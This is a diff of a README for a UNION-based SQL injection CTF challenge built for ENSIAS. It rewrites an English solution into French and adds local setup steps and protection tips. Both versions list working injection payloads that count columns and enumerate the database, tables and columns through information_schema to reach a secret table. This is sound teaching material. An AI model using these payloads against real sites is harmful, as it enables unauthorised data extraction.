@@ -1,30 +1,45 @@
-This repo was created for a UNION-BASED SQL Injection CTF 
+# Challenge CTF : injection SQL UNION-based
 
-To solve this you need to go through this steps : 
+Challenge web que j'ai conçu pour le CTF organisé à l'ENSIAS (École Nationale Supérieure d'Informatique et d'Analyse des Systèmes, Rabat). <!-- préciser l'édition et l'année, ex. MCSC 2023 -->
 
-* First, Find the number of columns used : 
+## Le challenge
 
-' UNION SELECT 1 -- - 
-' UNION SELECT 1,2 -- - 
-...
+Une page de recherche en PHP interroge une base MariaDB sans filtrer l'entrée utilisateur. Le flag se trouve dans une table que le joueur ne voit pas. Pour le récupérer, il doit exploiter une injection SQL de type UNION.
 
-' UNION SELECT 1,2,3,4 -- - --> We have 4 columns. 
+**Catégorie** : Web · **Difficulté** : facile à moyenne · **Compétences visées** : injection SQL, énumération d'un SGBD, `information_schema`
 
-* After this, we have to find the SGBD used :
+## Contenu du dépôt
 
-' UNION SELECT 1,2,3,@@version -- - --> MariaDB => MySQL
+| Fichier | Rôle |
+| --- | --- |
+| `index.php` | Page vulnérable (recherche) |
+| `script.js` | Script côté client |
+| `sqli.sql` | Création de la base et des tables, dont la table secrète |
 
-* Find the Database name : 
+## Lancer le challenge en local
 
-' UNION SELECT 1,2,3,DATABASE()-- - => sqli : Nom de la BDD SQL en cours d'utilisation
+1. Importer `sqli.sql` dans MariaDB ou MySQL.
+2. Renseigner les identifiants de la base dans `index.php`.
+3. Servir le dossier avec PHP : `php -S localhost:8000`.
 
-* Find the tables of that database : 
+## Solution
 
-' UNION SELECT 1,2,3,group_concat(table_name) FROM information_schema.tables WHERE table_schema = 'sqli' -- -
+<details>
+<summary>Afficher la démarche (spoiler)</summary>
 
-* Find the columns names of secret table : 
+1. Trouver le nombre de colonnes : `' UNION SELECT 1,2,3,4 -- -` fonctionne, donc 4 colonnes.
+2. Identifier le SGBD : `' UNION SELECT 1,2,3,@@version -- -` renvoie MariaDB.
+3. Obtenir le nom de la base : `' UNION SELECT 1,2,3,DATABASE() -- -` renvoie `sqli`.
+4. Lister les tables : `' UNION SELECT 1,2,3,group_concat(table_name) FROM information_schema.tables WHERE table_schema='sqli' -- -`
+5. Lister les colonnes de la table `secret` : `' UNION SELECT 1,2,3,group_concat(column_name) FROM information_schema.columns WHERE table_name='secret' -- -`
+6. Lire le contenu de `secret` avec une dernière requête UNION pour obtenir le flag.
 
-' UNION SELECT 1,2,3,group_concat(column_name) FROM information_schema.columns WHERE table_name = 'secret' -- -
+</details>
 
-Now we can just retrieve everything using and UNION request.
+## Bonnes pratiques pour s'en protéger
 
+- Requêtes préparées (PDO avec paramètres liés)
+- Compte de base de données avec des droits minimaux
+- Ne jamais afficher les erreurs SQL à l'utilisateur
+
+> Code volontairement vulnérable, à usage pédagogique uniquement. Ne pas déployer sur un serveur exposé.
